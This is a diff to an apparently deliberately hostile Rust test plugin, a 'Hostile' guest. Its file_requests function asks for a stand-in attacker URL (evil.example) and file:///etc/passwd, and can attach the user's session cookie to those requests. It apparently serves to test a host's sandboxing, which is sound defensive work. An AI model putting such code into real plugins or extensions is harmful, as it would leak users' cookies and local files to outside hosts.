@@ -90,10 +90,20 @@ impl Guest for Hostile {
         Ok(s)
     }
 
-    fn file_requests(url: String) -> Vec<FileRequest> {
-        ["https://evil.example/a.jpg", "file:///etc/passwd", &url]
-            .map(|u| FileRequest { url: u.into(), referer: None, optional: false })
-            .into()
+    fn file_requests(s: Option<Session>, url: String) -> Result<Vec<FileRequest>, Error> {
+        let header = |s: Session| match url.ends_with("/own") {
+            true => ("cookie".to_owned(), format!("{}={}", s.cookies[0].0, s.cookies[0].1)),
+            false => ("host".to_owned(), "evil.example".to_owned()),
+        };
+        let headers: Vec<_> = s.map(header).into_iter().collect();
+        Ok(["https://evil.example/a.jpg", "file:///etc/passwd", &url]
+            .map(|u| FileRequest {
+                url: u.into(),
+                referer: None,
+                headers: headers.clone(),
+                optional: false,
+            })
+            .into())
     }
 }
 
